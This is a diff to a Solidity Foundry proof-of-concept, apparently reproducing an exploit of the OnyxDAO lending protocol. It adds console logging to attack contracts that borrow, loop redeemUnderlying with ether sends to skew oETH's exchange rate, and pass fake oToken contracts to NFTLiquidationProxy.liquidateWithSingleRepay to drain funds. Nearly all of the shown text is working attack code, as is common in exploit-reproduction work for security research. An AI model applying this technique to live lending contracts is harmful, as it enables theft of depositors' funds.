@@ -47,6 +47,19 @@ contract OnyxDAO_exp is Test {
 
     function testPoC() public {
         vm.startPrank(attacker);
+
+        uint256 extraRepay = IFS(NFTLiquidationProxy).extraRepayAmount();
+        console.log("extraRepay:", extraRepay);
+
+        uint256 v = IFS(oETH).totalSupply();
+        console.log("v:", v);
+
+        uint256 r = IFS(oETH).exchangeRateStored();
+        console.log("r:", r);
+        uint256 b = IFS(oETH).totalBorrows();
+        console.log("b:", b);
+        uint256 rs = IFS(oETH).totalReserves();
+        console.log("rs:", rs);
         AttackerC attackerC = new AttackerC();
 
         // tx: 
@@ -88,14 +101,27 @@ contract AttackerC {
 
         IFS(weth).withdraw(balWETH); // L8
         uint256 cashOETH1 =  IFS(oETH).getCash(); // L11
+        console.log("Cash OETH1:", cashOETH1);
         IFS(oETH).mint{value: balWETH - 0.5 ether}(); // L12
+        uint256 v = IFS(oETH).totalSupply();
+        console.log("v:", v);
+        uint256 r = IFS(oETH).exchangeRateStored();
+        console.log("r:", r);
+        uint256 b = IFS(oETH).totalBorrows();
+        console.log("b:", b);
+        uint256 rs = IFS(oETH).totalReserves();
+        console.log("rs:", rs);
 
         address[] memory markets = IFS(Unitroller).getAllMarkets(); // L22
         IFS(Unitroller).enterMarkets(markets); // L24 WHY?
 
         uint256 cashOETH2 = IFS(oETH).getCash(); // L36
+        console.log("Cash OETH2:", cashOETH2);
         IFS(oETH).borrow(cashOETH1); // L37
         // go to fallback
+           uint256 v1 = IFS(oETH).totalSupply();
+        console.log("v:", v1);
+
 
         uint256 cash0 = IFS(oXCN).getCash(); // L201
         IFS(oXCN).borrow(cash0); // L205
@@ -133,6 +159,8 @@ contract AttackerC {
 
         IFS(VUSD).transfer(fake_oTokenRepay, 1); // L2313
         
+        uint256 extraRepay = IFS(NFTLiquidationProxy).extraRepayAmount();
+        console.log("extraRepay:", extraRepay);
         IFS(NFTLiquidationProxy).liquidateWithSingleRepay( // L2316
             payable(address(this)),
             fake_oTokenCollateral,
@@ -172,24 +200,35 @@ contract AttackerC2 {
         uint256 y = 330454691 + 10;
 
         IFS _oETH = IFS(oETH);
-        _oETH.exchangeRateStored(); // view
-        oETH.call{value: x}("");
+        uint256 rate = _oETH.exchangeRateStored();
 
+        console.log("Exchange rate:", rate);
+
+        (bool success, bytes memory data) = oETH.call{value: x}("");
+        console.log("Call success:", success);
+        console.log("Call data length:", data.length);
 
         for (uint i; i < 54; i++) {
-            _oETH.exchangeRateStored(); // view 
+            rate = _oETH.exchangeRateStored();
+            // console.log("Loop exchange rate:", rate);
+            
             _oETH.redeemUnderlying(y); 
-            _oETH.exchangeRateStored(); // view 
-            oETH.call{value: x}(""); 
+            
+            rate = _oETH.exchangeRateStored();
+            // console.log("Post-redeem exchange rate:", rate);
+            
+            (success, data) = oETH.call{value: x}(""); 
+            // console.log("Loop call success:", success);
+            // console.log("Loop call data length:", data.length);
         }
         
-        _oETH.exchangeRateStored(); // view
+        rate = _oETH.exchangeRateStored();
+        console.log("Final exchange rate:", rate);
         _oETH.redeemUnderlying(y);
         payable(address(msg.sender)).transfer(address(this).balance);
     }
 
-    receive() external payable {
-    }
+    receive() external payable {}
 }
 
 contract Fake_oTokenRepay {
@@ -222,6 +261,7 @@ contract Fake_oTokenRepay {
     }
 
     function transfer(address, uint256) external returns(bool) {
+        console.log("msg.sender:", msg.sender);
         IFS(VUSD).approve(oVUSD, type(uint256).max); // L2477
         IFS(oVUSD).liquidateBorrow(attackerC, 1, oETH); // L2480
         uint256 bal_oETH = IFS(oETH).balanceOf(address(this)); // L2691
@@ -258,6 +298,12 @@ contract Fake_oTokenCollateral {
 }
 
 interface IFS is IERC20 {
+
+    function extraRepayAmount() external view returns (uint256);
+    function totalReserves() external view returns (uint256);
+    function totalBorrows() external view returns (uint256);
+    function totalSupply() external view returns (uint256);
+
     // balancerVault
     function flashLoan(
         address recipient,
